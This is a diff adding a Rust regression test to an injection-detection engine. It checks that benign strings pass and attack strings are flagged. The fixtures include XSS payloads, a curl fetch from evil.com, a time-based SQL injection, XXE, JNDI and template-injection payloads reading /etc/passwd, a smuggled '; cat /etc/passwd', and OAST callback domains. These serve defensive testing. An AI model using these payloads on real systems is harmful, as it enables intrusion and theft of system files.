@@ -1035,6 +1035,146 @@ fn compiler_frontend_parser_regressions() {
 }
 
 #[test]
+fn v2_2_precision_attribution_oast_and_jelly_regressions() {
+    // P1.1 XSS: benign `javascript:void(null)` and plain `<link rel="stylesheet">`.
+    assert_benign(
+        Language::Xss,
+        &[
+            r#"{"destination":"javascript:void(null);"}"#,
+            "javascript:void(null)",
+            r#"<link type="text/css" rel="stylesheet" href="//static.example.com/cart.min.css">"#,
+        ],
+    );
+    assert_detects(
+        Language::Xss,
+        &[
+            (
+                r#"<link rel="stylesheet" href="javascript:alert(1)">"#,
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+            (
+                r#"<link rel="stylesheet" onload="alert(1)" href="https://example.com/a.css">"#,
+                Tier::High,
+                "xss.event_handler",
+            ),
+        ],
+    );
+
+    // P1.2 Shell: `.sh` extension boundary, V8 JS stack trace, `ping` prose, and
+    // URL-decoded high-entropy AppNexus `anj` cookie noise.
+    assert_benign(
+        Language::Shell,
+        &[
+            "div.page-width>div.shopall.container>a.btn",
+            "TypeError: x\n    at eval (eval at b (https://example.com/main.js:1:10), <anonymous>:3:5)",
+            "ping event from https://www.example.com",
+            "dTM7k!M4/d@iW]jjN[V Vn^pmIXQBEaB ?1B#]#Qt9yhtj.Jwgo5Ck2Yo8]7JN%ow_yaFVu)6sn.]Zh^Yp) !R3X9Z$z/3[etuQ1#3n3TE$x2HTzj6mVU?<p'F7zRGLIr S)2uUhmMDduL1=rK@YDD/(u695oc`id`EO%WDgu(7V[h3xLihm6ivQWNro%n_BeC^x SehIvT1a/nY)",
+        ],
+    );
+    assert_detects(
+        Language::Shell,
+        &[
+            ("echo pwn > /tmp/evil.sh", Tier::High, "shell.redirection"),
+            ("echo pwn > shell.sh?x=1", Tier::High, "shell.redirection"),
+            (
+                "curl http://evil.com/s.sh",
+                Tier::High,
+                "shell.command_chain",
+            ),
+        ],
+    );
+
+    // P1.3 SSRF: W3C Content-Security-Policy strings containing `localhost` are benign.
+    assert_benign(
+        Language::Ssrf,
+        &[
+            "default-src 'self' 'unsafe-inline'; connect-src 'self' http://localhost:3000 https://api.example.com",
+            "style-src 'self' 'unsafe-inline'; img-src * data:; connect-src http://127.0.0.1:8080",
+        ],
+    );
+    assert_detects(
+        Language::Ssrf,
+        &[("http://localhost:3000/admin", Tier::High, "ssrf.loopback")],
+    );
+
+    // P1.4 SQL: embedded `));(SELECT ...)` stacked breakout.
+    assert_detects(
+        Language::Sql,
+        &[(
+            "/embed));(SELECT * FROM (SELECT(SLEEP(5)))vIOt)#",
+            Tier::High,
+            "sql.stacked_statement",
+        )],
+    );
+
+    // P2.1 Outermost-container attribution order (`DETECT_ORDER`).
+    let engine = Engine::new(Config::default().with_decode());
+    let xxe = engine
+        .detect(br#"<!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>"#)
+        .expect("XXE must be detected");
+    assert_eq!(xxe.language, Language::Xml);
+    let jndi = engine
+        .detect(b"${jndi:ldap://127.0.0.1/a}")
+        .expect("JNDI must be detected");
+    assert_eq!(jndi.language, Language::Lookup);
+    let ssti = engine
+        .detect(b"{{ cycler.__init__.__globals__.os.popen('cat /etc/passwd').read() }}")
+        .expect("SSTI must be detected");
+    assert_eq!(ssti.language, Language::Template);
+    let shell_path = engine
+        .detect(b"; cat /etc/passwd")
+        .expect("Shell must be detected");
+    assert_eq!(shell_path.language, Language::Shell);
+    let ssrf_path = engine
+        .detect(b"file:///etc/passwd")
+        .expect("SSRF must be detected");
+    assert_eq!(ssrf_path.language, Language::Ssrf);
+
+    // P2.2 Opt-in configurable SSRF OAST domains (empty by default).
+    assert!(engine.detect(b"https://abc123.oastify.com/cb").is_none());
+    let oast_engine = Engine::new(
+        Config::default()
+            .with_decode()
+            .with_ssrf_oast_domains([".oastify.com", "interact.sh"]),
+    );
+    let oast_hit = oast_engine
+        .detect(b"https://abc123.oastify.com/cb")
+        .expect("configured OAST subdomain must fire");
+    assert_eq!(oast_hit.language, Language::Ssrf);
+    assert_eq!(oast_hit.finding.tier, Tier::High);
+    assert_eq!(oast_hit.finding.construct, "ssrf.oast_domain");
+    assert!(
+        oast_engine.detect(b"https://not-oastify.com/cb").is_none(),
+        "must not match partial domain suffix without dot boundary"
+    );
+
+    // P2.3 ServiceNow Apache Commons Jelly `<g:evaluate>` / `<g2:evaluate>`.
+    assert_detects(
+        Language::Template,
+        &[
+            (
+                r#"<g:evaluate jelly="true">gs.addInfoMessage(1)</g:evaluate>"#,
+                Tier::High,
+                "template.jelly_evaluate",
+            ),
+            (
+                "<g2:evaluate>var x = 1;</g2:evaluate>",
+                Tier::High,
+                "template.jelly_evaluate",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Template,
+        &[
+            r#"<a href="https://example.com:8443/evaluate">link</a>"#,
+            "<g:evaluated>ok</g:evaluated>",
+        ],
+    );
+}
+
+#[test]
 fn all_analysers_handle_arbitrary_bytes_without_panic() {
     let mut state = 0x51a7_cafe_1234_5678u64;
     let mut next = || {
